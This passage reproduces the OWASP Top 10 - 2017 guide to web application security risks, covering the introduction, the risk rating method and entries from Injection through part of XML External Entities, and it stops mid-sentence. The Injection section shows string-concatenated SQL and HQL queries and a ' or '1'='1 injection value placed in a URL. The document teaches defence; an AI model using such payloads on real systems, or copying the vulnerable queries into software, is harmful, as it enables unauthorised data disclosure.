@@ -1,0 +1,1505 @@
+OWASP Top 10 - 2017
+
+The Ten Most Critical Web Application Security Risks
+
+https://owasp.org  This work is licensed under a
+                   Creative Commons Attribution-ShareAlike 4.0 International License
+TOC Table of Contents 1
+
+Table of Contents                                             About OWASP
+
+       TOC - About OWASP ……………………………… 1                       The Open Web Application Security Project (OWASP) is an
+        FW - Foreword …………..………………...……… 2                    open community dedicated to enabling organizations to
+            I - Introduction ………..……………….……..… 3              develop, purchase, and maintain applications and APIs that
+         RN - Release Notes …………..………….…..….. 4               can be trusted.
+
+       Risk - Application Security Risks …………….…… 5           At OWASP, you'll find free and open:
+        T10 - OWASP Top 10 Application Security
+                                                              • Application security tools and standards.
+               Risks – 2017 …………..……….....….…… 6              • Complete books on application security testing, secure
+ A1:2017 - Injection …….………..……………………… 7
+ A2:2017 - Broken Authentication ……………………... 8                  code development, and secure code review.
+ A3:2017 - Sensitive Data Exposure ………………….. 9                • Presentations and videos.
+ A4:2017 - XML External Entities (XXE) ……………... 10            • Cheat sheets on many common topics.
+ A5:2017 - Broken Access Control ……………...…….. 11              • Standard security controls and libraries.
+ A6:2017 - Security Misconfiguration ………………….. 12             • Local chapters worldwide.
+ A7:2017 - Cross-Site Scripting (XSS) ….…………….. 13            • Cutting edge research.
+ A8:2017 - Insecure Deserialization …………………… 14               • Extensive conferences worldwide.
+ A9:2017 - Using Components with Known                        • Mailing lists.
+
+               Vulnerabilities .……………………………… 15               Learn more at: https://www.owasp.org.
+A10:2017 - Insufficient Logging & Monitoring….…..….. 16
+                                                              All OWASP tools, documents, videos, presentations, and
+         +D - What’s Next for Developers ….………..….. 17        chapters are free and open to anyone interested in improving
+         +T - What’s Next for Security Testers .……..….. 18    application security.
+         +O - What’s Next for Organizations ….....…….... 19
+         +A - What’s Next for Application Managers ...... 20  We advocate approaching application security as a people,
+         +R - Note About Risks ……..……………………. 21               process, and technology problem, because the most
+       +RF - Details About Risk Factors ……………..…. 22          effective approaches to application security require
+     +DAT - Methodology and Data …..………………… 23                improvements in these areas.
+     +ACK - Acknowledgements ………………..………. 24
+                                                              OWASP is a new kind of organization. Our freedom from
+                                                              commercial pressures allows us to provide unbiased,
+                                                              practical, and cost-effective information about application
+                                                              security.
+
+                                                              OWASP is not affiliated with any technology company,
+                                                              although we support the informed use of commercial security
+                                                              technology. OWASP produces many types of materials in a
+                                                              collaborative, transparent, and open way.
+
+                                                              The OWASP Foundation is the non-profit entity that ensures
+                                                              the project's long-term success. Almost everyone associated
+                                                              with OWASP is a volunteer, including the OWASP board,
+                                                              chapter leaders, project leaders, and project members.
+                                                              We support innovative security research with grants and
+                                                              infrastructure.
+
+                                                              Come join us!
+
+Copyright and License
+
+                              Copyright © 2003 – 2017 The OWASP Foundation
+
+                              This document is released under the Creative Commons Attribution Share-Alike 4.0 license.
+                              For any reuse or distribution, you must make it clear to others the license terms of this work.
+FW Foreword 2
+
+Foreword
+
+Insecure software is undermining our financial, healthcare, defense, energy, and other critical infrastructure. As our software
+becomes increasingly complex, and connected, the difficulty of achieving application security increases exponentially. The
+rapid pace of modern software development processes makes the most common risks essential to discover and resolve
+quickly and accurately. We can no longer afford to tolerate relatively simple security problems like those presented in this
+OWASP Top 10.
+
+A great deal of feedback was received during the creation of the OWASP Top 10 - 2017, more than for any other equivalent
+OWASP effort. This shows how much passion the community has for the OWASP Top 10, and thus how critical it is for
+OWASP to get the Top 10 right for the majority of use cases.
+
+Although the original goal of the OWASP Top 10 project was simply to raise awareness amongst developers and managers,
+it has become the de facto application security standard.
+
+In this release, issues and recommendations are written concisely and in a testable way to assist with the adoption of the
+OWASP Top 10 in application security programs. We encourage large and high performing organizations to use the OWASP
+Application Security Verification Standard (ASVS) if a true standard is required, but for most, the OWASP Top 10 is a great
+start on the application security journey.
+
+We have written up a range of suggested next steps for different users of the OWASP Top 10, including What’s Next for
+Developers, What’s Next for Security Testers, What’s Next for Organizations, which is suitable for CIOs and CISOs, and
+What’s Next for Application Managers, which is suitable for application managers or anyone responsible for the lifecycle of
+the application.
+
+In the long term, we encourage all software development teams and organizations to create an application security program
+that is compatible with your culture and technology. These programs come in all shapes and sizes. Leverage your
+organization's existing strengths to measure and improve your application security program using the Software Assurance
+Maturity Model.
+
+We hope that the OWASP Top 10 is useful to your application security efforts. Please don't hesitate to contact OWASP with
+your questions, comments, and ideas at our GitHub project repository:
+
+• https://github.com/OWASP/Top10/issues
+
+You can find the OWASP Top 10 project and translations here:
+
+• https://www.owasp.org/index.php/top10
+
+Lastly, we wish to thank the founding leadership of the OWASP Top 10 project, Dave Wichers and Jeff Williams, for all their
+efforts, and believing in us to get this finished with the community's help. Thank you!
+
+• Andrew van der Stock
+• Brian Glas
+• Neil Smithline
+• Torsten Gigler
+
+Project Sponsorship
+
+Thanks to Autodesk for sponsoring the OWASP Top 10 - 2017.
+
+Organizations and individuals that have provided vulnerability prevalence data or other assistance are listed on the
+Acknowledgements page.
+  I Introduction 3
+
+Welcome to the OWASP Top 10 - 2017!
+
+This major update adds several new issues, including two issues selected by the community - A8:2017-Insecure
+Deserialization and A10:2017-Insufficient Logging and Monitoring. Two key differentiators from previous OWASP Top 10
+releases are the substantial community feedback and extensive data assembled from dozens of organizations, possibly the
+largest amount of data ever assembled in the preparation of an application security standard. This provides us with
+confidence that the new OWASP Top 10 addresses the most impactful application security risks currently facing
+organizations.
+
+The OWASP Top 10 - 2017 is based primarily on 40+ data submissions from firms that specialize in application security and
+an industry survey that was completed by over 500 individuals. This data spans vulnerabilities gathered from hundreds of
+organizations and over 100,000 real-world applications and APIs. The Top 10 items are selected and prioritized according to
+this prevalence data, in combination with consensus estimates of exploitability, detectability, and impact.
+
+A primary aim of the OWASP Top 10 is to educate developers, designers, architects, managers, and organizations about the
+consequences of the most common and most important web application security weaknesses. The Top 10 provides basic
+techniques to protect against these high risk problem areas, and provides guidance on where to go from here.
+
+Roadmap for future activities                                  Attribution
+
+Don't stop at 10. There are hundreds of issues that could      We'd like to thank the organizations that contributed their
+affect the overall security of a web application as discussed  vulnerability data to support the 2017 update. We received
+in the OWASP Developer's Guide and the OWASP Cheat             more than 40 responses to the call for data. For the first
+Sheet Series. These are essential reading for anyone           time, all the data contributed to a Top 10 release, and the full
+developing web applications and APIs. Guidance on how to       list of contributors is publicly available. We believe this is one
+effectively find vulnerabilities in web applications and APIs  of the larger, more diverse collections of vulnerability data
+is provided in the OWASP Testing Guide.                        ever publicly collected.
+
+Constant change. The OWASP Top 10 will continue to             As there are more contributors than space here, we have
+change. Even without changing a single line of your            created a dedicated page to recognize the contributions
+application's code, you may become vulnerable as new           made. We wish to give heartfelt thanks to these
+flaws are discovered and attack methods are refined.           organizations for being willing to be on the front lines by
+Please review the advice at the end of the Top 10 in What's    publicly sharing vulnerability data from their efforts. We hope
+Next For Developers, Security Testers, Organizations, and      this will continue to grow and encourage more organizations
+Application Managers for more information.                     to do the same and possibly be seen as one of the key
+                                                               milestones of evidence-based security. The OWASP Top 10
+Think positive. When you're ready to stop chasing              would not be possible without these amazing contributions.
+vulnerabilities and focus on establishing strong application
+security controls, the OWASP Proactive Controls project        A big thank you to the more than 500 individuals who took
+provides a starting point to help developers build security    the time to complete the industry ranked survey. Your voice
+into their application and the OWASP Application Security      helped determine two new additions to the Top 10. The
+Verification Standard (ASVS) is a guide for organizations      additional comments, notes of encouragement,
+and application reviewers on what to verify.                   and criticisms were all appreciated. We know your time is
+                                                               valuable and we wanted to say thanks.
+Use tools wisely. Security vulnerabilities can be quite
+complex and deeply buried in code. In many cases, the          We would like to thank those individuals who have
+most cost-effective approach for finding and eliminating       contributed significant constructive comments and time
+these weaknesses is human experts armed with advanced          reviewing this update to the Top 10. As much as possible,
+tools. Relying on tools alone provides a false sense of        we have listed them on the ‘Acknowledgements’ page.
+security and is not recommended.
+                                                               And finally, we'd like to thank in advance all the translators
+Push left, right, and everywhere. Focus on making              out there who will translate this release of the Top 10 into
+security an integral part of your culture throughout your      numerous different languages, helping to make the OWASP
+development organization. Find out more in the OWASP           Top 10 more accessible to the entire planet.
+Software Assurance Maturity Model (SAMM).
+RN Release Notes 4
+
+What changed from 2013 to 2017?
+
+Change has accelerated over the last four years, and the OWASP Top 10 needed to change. We've completely refactored the
+OWASP Top 10, revamped the methodology, utilized a new data call process, worked with the community, re-ordered our risks, re-
+written each risk from the ground up, and added references to frameworks and languages that are now commonly used.
+
+Over the last few years, the fundamental technology and architecture of applications has changed significantly:
+• Microservices written in node.js and Spring Boot are replacing traditional monolithic applications. Microservices come with their
+
+  own security challenges including establishing trust between microservices, containers, secret management, etc. Old code never
+  expected to be accessible from the Internet is now sitting behind an API or RESTful web service to be consumed by Single Page
+  Applications (SPAs) and mobile applications. Architectural assumptions by the code, such as trusted callers, are no longer valid.
+• Single page applications, written in JavaScript frameworks such as Angular and React, allow the creation of highly modular
+  feature-rich front ends. Client-side functionality that has traditionally been delivered server-side brings its own security challenges.
+• JavaScript is now the primary language of the web with node.js running server side and modern web frameworks such as
+  Bootstrap, Electron, Angular, and React running on the client.
+
+New issues, supported by data:
+• A4:2017-XML External Entities (XXE) is a new category primarily supported by source code analysis security testing tools
+
+  (SAST) data sets.
+
+New issues, supported by the community:
+We asked the community to provide insight into two forward looking weakness categories. After over 500 peer submissions, and
+removing issues that were already supported by data (such as Sensitive Data Exposure and XXE), the two new issues are:
+• A8:2017-Insecure Deserialization, which permits remote code execution or sensitive object manipulation on affected platforms.
+• A10:2017-Insufficient Logging and Monitoring, the lack of which can prevent or significantly delay malicious activity and breach
+
+  detection, incident response, and digital forensics.
+
+Merged or retired, but not forgotten:
+• A4-Insecure Direct Object References and A7-Missing Function Level Access Control merged into A5:2017-Broken Access
+
+  Control.
+• A8-Cross-Site Request Forgery (CSRF), as many frameworks include CSRF defenses, it was found in only 5% of applications.
+• A10-Unvalidated Redirects and Forwards, while found in approximately 8% of applications, it was edged out overall by XXE.
+
+          OWASP Top 10 - 2013                           OWASP Top 10 - 2017
+
+A1 – Injection                                         A1:2017-Injection
+
+A2 – Broken Authentication and Session Management  A2:2017-Broken Authentication
+
+A3 – Cross-Site Scripting (XSS)                        A3:2017-Sensitive Data Exposure
+
+A4 – Insecure Direct Object References [Merged+A7]    ∪ A4:2017-XML External Entities (XXE) [NEW]
+A5 – Security Misconfiguration
+                                                       A5:2017-Broken Access Control [Merged]
+
+A6 – Sensitive Data Exposure                           A6:2017-Security Misconfiguration
+
+A7 – Missing Function Level Access Contr [Merged+A4]  ∪ A7:2017-Cross-Site Scripting (XSS)
+A8 – Cross-Site Request Forgery (CSRF)
+                                                       A8:2017-Insecure Deserialization [NEW, Community]
+
+A9 – Using Components with Known Vulnerabilities       A9:2017-Using Components with Known Vulnerabilities
+
+A10 – Unvalidated Redirects and Forwards               A10:2017-Insufficient Logging&Monitoring [NEW,Comm.]
+Risk Application Security Risks 5
+
+What Are Application Security Risks?
+
+Attackers can potentially use many different paths through your application to do harm to your business or organization. Each
+of these paths represents a risk that may, or may not, be serious enough to warrant attention.
+
+Threat                    Attack           Security     Security                      Technical  Business
+Agents                    Vectors        Weaknesses     Controls                       Impacts    Impacts
+
+                          Attack         Weakness                    Control                     Impact
+                          Attack                                                                 Impact
+                          Attack         Weakness                    Control            Asset    Impact
+                                                                                      Function
+                                         Weakness
+                                                                                        Asset
+
+                                         Weakness                    Control
+
+Sometimes these paths are trivial to find and exploit, and sometimes they are extremely difficult. Similarly, the harm that is
+caused may be of no consequence, or it may put you out of business. To determine the risk to your organization, you can
+evaluate the likelihood associated with each threat agent, attack vector, and security weakness and combine it with an
+estimate of the technical and business impact to your organization. Together, these factors determine your overall risk.
+
+What’s My Risk?                                                                       References
+
+The OWASP Top 10 focuses on identifying the most serious web application              OWASP
+security risks for a broad array of organizations. For each of these risks, we
+provide generic information about likelihood and technical impact using the           • OWASP Risk Rating Methodology
+following simple ratings scheme, which is based on the OWASP Risk Rating              • Article on Threat/Risk Modeling
+Methodology.
+                                                                                      External
+ Threat   Exploitability    Weakness      Weakness       Technical   Business
+ Agents                     Prevalence   Detectability    Impacts     Impacts         • ISO 31000: Risk Management Std
+             Easy: 3      Widespread: 3                  Severe: 3                    • ISO 27001: ISMS
+ Appli-    Average: 2      Common: 2        Easy: 3     Moderate: 2  Business         • NIST Cyber Framework (US)
+ cation    Difficult: 1   Uncommon: 1     Average: 2      Minor: 1   Specific         • ASD Strategic Mitigations (AU)
+Specific                                  Difficult: 1                                • NIST CVSS 3.0
+                                                                                      • Microsoft Threat Modelling Tool
+
+In this edition, we have updated the risk rating system to assist in calculating the
+likelihood and impact of any given risk. For more details, please see Note About
+Risks.
+
+Each organization is unique, and so are the threat actors for that organization,
+their goals, and the impact of any breach. If a public interest organization uses a
+content management system (CMS) for public information and a health system
+uses that same exact CMS for sensitive health records, the threat actors and
+business impacts can be very different for the same software. It is critical to
+understand the risk to your organization based on applicable threat agents and
+business impacts.
+
+Where possible, the names of the risks in the Top 10 are aligned with Common
+Weakness Enumeration (CWE) weaknesses to promote generally accepted
+naming conventions and to reduce confusion.
+T10 Application Security Risks – 2017 OWASP Top 10 6
+
+A1:2017-          Injection flaws, such as SQL, NoSQL, OS, and LDAP injection, occur when untrusted data is sent
+Injection         to an interpreter as part of a command or query. The attacker’s hostile data can trick the
+                  interpreter into executing unintended commands or accessing data without proper authorization.
+
+A2:2017-Broken    Application functions related to authentication and session management are often implemented
+Authentication    incorrectly, allowing attackers to compromise passwords, keys, or session tokens, or to exploit
+                  other implementation flaws to assume other users’ identities temporarily or permanently.
+
+    A3:2017-      Many web applications and APIs do not properly protect sensitive data, such as financial,
+Sensitive Data    healthcare, and PII. Attackers may steal or modify such weakly protected data to conduct credit
+                  card fraud, identity theft, or other crimes. Sensitive data may be compromised without extra
+   Exposure       protection, such as encryption at rest or in transit, and requires special precautions when
+                  exchanged with the browser.
+A4:2017-XML
+    External      Many older or poorly configured XML processors evaluate external entity references within XML
+                  documents. External entities can be used to disclose internal files using the file URI handler,
+Entities (XXE)    internal file shares, internal port scanning, remote code execution, and denial of service attacks.
+
+A5:2017-Broken    Restrictions on what authenticated users are allowed to do are often not properly enforced.
+Access Control    Attackers can exploit these flaws to access unauthorized functionality and/or data, such as access
+                  other users' accounts, view sensitive files, modify other users’ data, change access rights, etc.
+
+A6:2017-Security  Security misconfiguration is the most commonly seen issue. This is commonly a result of insecure
+Misconfiguration  default configurations, incomplete or ad hoc configurations, open cloud storage, misconfigured
+                  HTTP headers, and verbose error messages containing sensitive information. Not only must all
+     A7:2017-     operating systems, frameworks, libraries, and applications be securely configured, but they must
+    Cross-Site    be patched and upgraded in a timely fashion.
+ Scripting (XSS)
+                  XSS flaws occur whenever an application includes untrusted data in a new web page without
+                  proper validation or escaping, or updates an existing web page with user-supplied data using a
+                  browser API that can create HTML or JavaScript. XSS allows attackers to execute scripts in the
+                  victim’s browser which can hijack user sessions, deface web sites, or redirect the user to
+                  malicious sites.
+
+    A8:2017-      Insecure deserialization often leads to remote code execution. Even if deserialization flaws do not
+    Insecure      result in remote code execution, they can be used to perform attacks, including replay attacks,
+Deserialization   injection attacks, and privilege escalation attacks.
+
+A9:2017-Using     Components, such as libraries, frameworks, and other software modules, run with the same
+ Components       privileges as the application. If a vulnerable component is exploited, such an attack can facilitate
+ with Known       serious data loss or server takeover. Applications and APIs using components with known
+Vulnerabilities   vulnerabilities may undermine application defenses and enable various attacks and impacts.
+
+   A10:2017-      Insufficient logging and monitoring, coupled with missing or ineffective integration with incident
+  Insufficient    response, allows attackers to further attack systems, maintain persistence, pivot to more systems,
+  Logging &       and tamper, extract, or destroy data. Most breach studies show time to detect a breach is over
+  Monitoring      200 days, typically detected by external parties rather than internal processes or monitoring.
+A1 Injection 7
+
+:2017
+
+Threat  Attack                                          Security                                 Impacts
+Agents  Vectors                                         Weakness
+
+App. Specific Exploitability: 3          Prevalence: 2                Detectability: 3             Technical: 3 Business ?
+
+Almost any source of data can be an      Injection flaws are very prevalent, particularly in     Injection can result in data loss,
+injection vector, environment            legacy code. Injection vulnerabilities are often found  corruption, or disclosure to
+variables, parameters, external and      in SQL, LDAP, XPath, or NoSQL queries, OS               unauthorized parties, loss of
+internal web services, and all types of  commands, XML parsers, SMTP headers,                    accountability, or denial of access.
+users. Injection flaws occur when an     expression languages, and ORM queries.                  Injection can sometimes lead to
+attacker can send hostile data to an                                                             complete host takeover.
+interpreter.                             Injection flaws are easy to discover when examining
+                                         code. Scanners and fuzzers can help attackers find      The business impact depends on the
+                                         injection flaws.                                        needs of the application and data.
+
+Is the Application Vulnerable?                                        How to Prevent
+
+An application is vulnerable to attack when:                          Preventing injection requires keeping data separate from
+                                                                      commands and queries.
+• User-supplied data is not validated, filtered, or sanitized by the
+  application.                                                        • The preferred option is to use a safe API, which avoids the use
+                                                                        of the interpreter entirely or provides a parameterized interface,
+• Dynamic queries or non-parameterized calls without context-           or migrate to use Object Relational Mapping Tools (ORMs).
+  aware escaping are used directly in the interpreter.                  Note: Even when parameterized, stored procedures can still
+                                                                        introduce SQL injection if PL/SQL or T-SQL concatenates
+• Hostile data is used within object-relational mapping (ORM)           queries and data, or executes hostile data with EXECUTE
+  search parameters to extract additional, sensitive records.           IMMEDIATE or exec().
+
+• Hostile data is directly used or concatenated, such that the        • Use positive or "whitelist" server-side input validation. This is
+  SQL or command contains both structure and hostile data in            not a complete defense as many applications require special
+  dynamic queries, commands, or stored procedures.                      characters, such as text areas or APIs for mobile applications.
+
+Some of the more common injections are SQL, NoSQL, OS                 • For any residual dynamic queries, escape special characters
+command, Object Relational Mapping (ORM), LDAP, and                     using the specific escape syntax for that interpreter.
+Expression Language (EL) or Object Graph Navigation Library             Note: SQL structure such as table names, column names, and
+(OGNL) injection. The concept is identical among all interpreters.      so on cannot be escaped, and thus user-supplied structure
+Source code review is the best method of detecting if                   names are dangerous. This is a common issue in report-writing
+applications are vulnerable to injections, closely followed by          software.
+thorough automated testing of all parameters, headers, URL,
+cookies, JSON, SOAP, and XML data inputs. Organizations can           • Use LIMIT and other SQL controls within queries to prevent
+include static source (SAST) and dynamic application test               mass disclosure of records in case of SQL injection.
+(DAST) tools into the CI/CD pipeline to identify newly introduced
+injection flaws prior to production deployment.
+
+Example Attack Scenarios                                              References
+
+Scenario #1: An application uses untrusted data in the                OWASP
+construction of the following vulnerable SQL call:
+                                                                      • OWASP Proactive Controls: Parameterize Queries
+ String query = "SELECT * FROM accounts WHERE                         • OWASP ASVS: V5 Input Validation and Encoding
+ custID='" + request.getParameter("id") + "'";                        • OWASP Testing Guide: SQL Injection, Command Injection,
+
+Scenario #2: Similarly, an application’s blind trust in frameworks      ORM injection
+may result in queries that are still vulnerable, (e.g. Hibernate      • OWASP Cheat Sheet: Injection Prevention
+Query Language (HQL)):                                                • OWASP Cheat Sheet: SQL Injection Prevention
+                                                                      • OWASP Cheat Sheet: Injection Prevention in Java
+ Query HQLQuery = session.createQuery("FROM accounts                  • OWASP Cheat Sheet: Query Parameterization
+ WHERE custID='" + request.getParameter("id") + "'");                 • OWASP Automated Threats to Web Applications – OAT-014
+
+In both cases, the attacker modifies the ‘id’ parameter value in      External
+their browser to send: ' or '1'='1. For example:
+                                                                      • CWE-77: Command Injection
+ http://example.com/app/accountView?id=' or '1'='1                    • CWE-89: SQL Injection
+                                                                      • CWE-564: Hibernate Injection
+This changes the meaning of both queries to return all the            • CWE-917: Expression Language Injection
+records from the accounts table. More dangerous attacks could         • PortSwigger: Server-side template injection
+modify or delete data, or even invoke stored procedures.
+A2 Broken Authentication 8
+
+:2017
+
+Threat  Attack                                          Security                                 Impacts
+Agents  Vectors                                         Weakness
+
+App. Specific Exploitability: 3          Prevalence: 2                  Detectability: 2           Technical: 3 Business ?
+
+Attackers have access to hundreds of     The prevalence of broken authentication is              Attackers have to gain access to only
+millions of valid username and           widespread due to the design and implementation of      a few accounts, or just one admin
+password combinations for credential     most identity and access controls. Session manage-      account to compromise the system.
+stuffing, default administrative         ment is the bedrock of authentication and access        Depending on the domain of the
+account lists, automated brute force,    controls, and is present in all stateful applications.  application, this may allow money
+and dictionary attack tools. Session                                                             laundering, social security fraud, and
+management attacks are well              Attackers can detect broken authentication using        identity theft, or disclose legally
+understood, particularly in relation to  manual means and exploit them using automated           protected highly sensitive information.
+unexpired session tokens.                tools with password lists and dictionary attacks.
+
+Is the Application Vulnerable?                                          How to Prevent
+
+Confirmation of the user's identity, authentication, and session        • Where possible, implement multi-factor authentication to
+management are critical to protect against authentication-related         prevent automated, credential stuffing, brute force, and stolen
+attacks.                                                                  credential re-use attacks.
+
+There may be authentication weaknesses if the application:              • Do not ship or deploy with any default credentials, particularly
+                                                                          for admin users.
+• Permits automated attacks such as credential stuffing, where
+  the attacker has a list of valid usernames and passwords.             • Implement weak-password checks, such as testing new or
+                                                                          changed passwords against a list of the top 10000 worst
+• Permits brute force or other automated attacks.                         passwords.
+
+• Permits default, weak, or well-known passwords, such as               • Align password length, complexity and rotation policies with
+  "Password1" or "admin/admin“.                                           NIST 800-63 B's guidelines in section 5.1.1 for Memorized
+                                                                          Secrets or other modern, evidence based password policies.
+• Uses weak or ineffective credential recovery and forgot-
+  password processes, such as "knowledge-based answers",                • Ensure registration, credential recovery, and API pathways are
+  which cannot be made safe.                                              hardened against account enumeration attacks by using the
+                                                                          same messages for all outcomes.
+• Uses plain text, encrypted, or weakly hashed passwords (see
+  A3:2017-Sensitive Data Exposure).                                     • Limit or increasingly delay failed login attempts. Log all failures
+                                                                          and alert administrators when credential stuffing, brute force, or
+• Has missing or ineffective multi-factor authentication.                 other attacks are detected.
+
+• Exposes Session IDs in the URL (e.g., URL rewriting).                 • Use a server-side, secure, built-in session manager that
+                                                                          generates a new random session ID with high entropy after
+• Does not rotate Session IDs after successful login.                     login. Session IDs should not be in the URL, be securely stored
+                                                                          and invalidated after logout, idle, and absolute timeouts.
+• Does not properly invalidate Session IDs. User sessions or
+  authentication tokens (particularly single sign-on (SSO) tokens)
+  aren’t properly invalidated during logout or a period of inactivity.
+
+Example Attack Scenarios                                                References
+
+Scenario #1: Credential stuffing, the use of lists of known             OWASP
+passwords, is a common attack. If an application does not
+implement automated threat or credential stuffing protections, the      • OWASP Proactive Controls: Implement Identity and
+application can be used as a password oracle to determine if the          Authentication Controls
+credentials are valid.
+                                                                        • OWASP ASVS: V2 Authentication, V3 Session Management
+Scenario #2: Most authentication attacks occur due to the               • OWASP Testing Guide: Identity, Authentication
+continued use of passwords as a sole factor. Once considered            • OWASP Cheat Sheet: Authentication
+best practices, password rotation and complexity requirements           • OWASP Cheat Sheet: Credential Stuffing
+are viewed as encouraging users to use, and reuse, weak                 • OWASP Cheat Sheet: Forgot Password
+passwords. Organizations are recommended to stop these                  • OWASP Cheat Sheet: Session Management
+practices per NIST 800-63 and use multi-factor authentication.          • OWASP Automated Threats Handbook
+
+Scenario #3: Application session timeouts aren’t set properly. A        External
+user uses a public computer to access an application. Instead of
+selecting “logout” the user simply closes the browser tab and           • NIST 800-63b: 5.1.1 Memorized Secrets
+walks away. An attacker uses the same browser an hour later,            • CWE-287: Improper Authentication
+and the user is still authenticated.                                    • CWE-384: Session Fixation
+A3 Sensitive Data Exposure 9
+
+:2017
+
+Threat  Attack                                            Security                               Impacts
+Agents  Vectors                                           Weakness
+
+App. Specific Exploitability: 2            Prevalence: 3           Detectability: 2                Technical: 3 Business ?
+
+Rather than directly attacking crypto,     Over the last few years, this has been the most       Failure frequently compromises all
+attackers steal keys, execute man-in-      common impactful attack. The most common flaw is      data that should have been protected.
+the-middle attacks, or steal clear text    simply not encrypting sensitive data. When crypto is  Typically, this information includes
+data off the server, while in transit, or  employed, weak key generation and management,         sensitive personal information (PII)
+from the user’s client, e.g. browser. A    and weak algorithm, protocol and cipher usage is      data such as health records, creden-
+manual attack is generally required.       common, particularly for weak password hashing        tials, personal data, and credit cards,
+Previously retrieved password              storage techniques. For data in transit, server side  which often require protection as
+databases could be brute forced by         weaknesses are mainly easy to detect, but hard for    defined by laws or regulations such as
+Graphics Processing Units (GPUs).          data at rest.                                         the EU GDPR or local privacy laws.
+
+Is the Application Vulnerable?                                     How to Prevent
+
+The first thing is to determine the protection needs of data in    Do the following, at a minimum, and consult the references:
+transit and at rest. For example, passwords, credit card numbers,  • Classify data processed, stored, or transmitted by an
+health records, personal information and business secrets
+require extra protection, particularly if that data falls under      application. Identify which data is sensitive according to privacy
+privacy laws, e.g. EU's General Data Protection Regulation           laws, regulatory requirements, or business needs.
+(GDPR), or regulations, e.g. financial data protection such as     • Apply controls as per the classification.
+PCI Data Security Standard (PCI DSS). For all such data:           • Don’t store sensitive data unnecessarily. Discard it as soon as
+                                                                     possible or use PCI DSS compliant tokenization or even
+• Is any data transmitted in clear text? This concerns protocols     truncation. Data that is not retained cannot be stolen.
+  such as HTTP, SMTP, and FTP. External internet traffic is        • Make sure to encrypt all sensitive data at rest.
+  especially dangerous. Verify all internal traffic e.g. between   • Ensure up-to-date and strong standard algorithms, protocols,
+  load balancers, web servers, or back-end systems.                  and keys are in place; use proper key management.
+                                                                   • Encrypt all data in transit with secure protocols such as TLS
+• Is sensitive data stored in clear text, including backups?         with perfect forward secrecy (PFS) ciphers, cipher prioritization
+                                                                     by the server, and secure parameters. Enforce encryption
+• Are any old or weak cryptographic algorithms used either by        using directives like HTTP Strict Transport Security (HSTS).
+  default or in older code?                                        • Disable caching for responses that contain sensitive data.
+                                                                   • Store passwords using strong adaptive and salted hashing
+• Are default crypto keys in use, weak crypto keys generated or      functions with a work factor (delay factor), such as Argon2,
+  re-used, or is proper key management or rotation missing?          scrypt, bcrypt, or PBKDF2.
+                                                                   • Verify independently the effectiveness of configuration and
+• Is encryption not enforced, e.g. are any user agent (browser)      settings.
+  security directives or headers missing?
+                                                                   References
+• Does the user agent (e.g. app, mail client) not verify if the
+  received server certificate is valid?                            OWASP
+
+See ASVS Crypto (V7), Data Prot (V9) and SSL/TLS (V10)             • OWASP Proactive Controls: Protect Data
+                                                                   • OWASP Application Security Verification Standard (V7,9,10)
+Example Attack Scenarios                                           • OWASP Cheat Sheet: Transport Layer Protection
+                                                                   • OWASP Cheat Sheet: User Privacy Protection
+Scenario #1: An application encrypts credit card numbers in a      • OWASP Cheat Sheets: Password and Cryptographic Storage
+database using automatic database encryption. However, this        • OWASP Security Headers Project; Cheat Sheet: HSTS
+data is automatically decrypted when retrieved, allowing an SQL    • OWASP Testing Guide: Testing for weak cryptography
+injection flaw to retrieve credit card numbers in clear text.
+                                                                   External
+Scenario #2: A site doesn't use or enforce TLS for all pages or
+supports weak encryption. An attacker monitors network traffic     • CWE-220: Exposure of sens. information through data queries
+(e.g. at an insecure wireless network), downgrades connections     • CWE-310: Cryptographic Issues; CWE-311: Missing Encryption
+from HTTPS to HTTP, intercepts requests, and steals the user's     • CWE-312: Cleartext Storage of Sensitive Information
+session cookie. The attacker then replays this cookie and hijacks  • CWE-319: Cleartext Transmission of Sensitive Information
+the user's (authenticated) session, accessing or modifying the     • CWE-326: Weak Encryption; CWE-327: Broken/Risky Crypto
+user's private data. Instead of the above they could alter all     • CWE-359: Exposure of Private Information (Privacy Violation)
+transported data, e.g. the recipient of a money transfer.
+
+Scenario #3: The password database uses unsalted or simple
+hashes to store everyone's passwords. A file upload flaw allows
+an attacker to retrieve the password database. All the unsalted
+hashes can be exposed with a rainbow table of pre-calculated
+hashes. Hashes generated by simple or fast hash functions may
+be cracked by GPUs, even if they were salted.
+A4 XML External Entities (XXE) 10
+
+:2017
+
+Threat  Attack                                        Security                              Impacts
+Agents  Vectors                                       Weakness
+
+App. Specific Exploitability: 2        Prevalence: 2                 Detectability: 3         Technical: 3 Business ?
+
+Attackers can exploit vulnerable XML   By default, many older XML processors allow          These flaws can be used to extract
+processors if they can upload XML or   specification of an external entity, a URI that is   data, execute a remote request from
+include hostile content in an XML      dereferenced and evaluated during XML processing.    the server, scan internal systems,
+document, exploiting vulnerable code,                                                       perform a denial-of-service attack, as
+dependencies or integrations.          SAST tools can discover this issue by inspecting     well as execute other attacks.
+                                       dependencies and configuration. DAST tools require
+                                       additional manual steps to detect and exploit this   The business impact depends on the
+                                       issue. Manual testers need to be trained in how to   protection needs of all affected
+                                       test for XXE, as it not commonly tested as of 2017.  application and data.
+
+Is the Application Vulnerable?                                       How to Prevent
+
+Applications and in particular XML-based web services or             Developer training is essential to identify and mitigate XXE.
+downstream integrations might be vulnerable to attack if:            Besides that, preventing XXE requires:
+
+• The application accepts XML directly or XML uploads,               • Whenever possible, use less complex data formats such as
+  especially from untrusted sources, or inserts untrusted data into    JSON, and avoiding serialization of sensitive data.
+  XML documents, which is then parsed by an XML processor.
+                                                                     • Patch or upgrade all XML processors and libraries in use by
+• Any of the XML processors in the application or SOAP based           the application or on the underlying operating system. Use
+  web services has document type definitions (DTDs) enabled.           dependency checkers. Update SOAP to SOAP 1.2 or higher.
+  As the exact mechanism for disabling DTD processing varies
+  by processor, it is good practice to consult a reference such as   • Disable XML external entity and DTD processing in all XML
+  the OWASP Cheat Sheet 'XXE Prevention’.                              parsers in the application, as per the OWASP Cheat Sheet
+                                                                       'XXE Prevention'.
+• If your application uses SAML for identity processing within
+  federated security or single sign on (SSO) purposes. SAML          • Implement positive ("whitelisting") server-side input validation,
+  uses XML for identity assertions, and may be vulnerable.             filtering, or sanitization to prevent hostile data within XML
+                                                                       documents, headers, or nodes.
+• If the application uses SOAP prior to version 1.2, it is likely
+  susceptible to XXE attacks if XML entities are being passed to     • Verify that XML or XSL file upload functionality validates
+  the SOAP framework.                                                  incoming XML using XSD validation or similar.
+
+• Being vulnerable to XXE attacks likely means that the              • SAST tools can help detect XXE in source code, although
+  application is vulnerable to denial of service attacks including     manual code review is the best alternative in large, complex
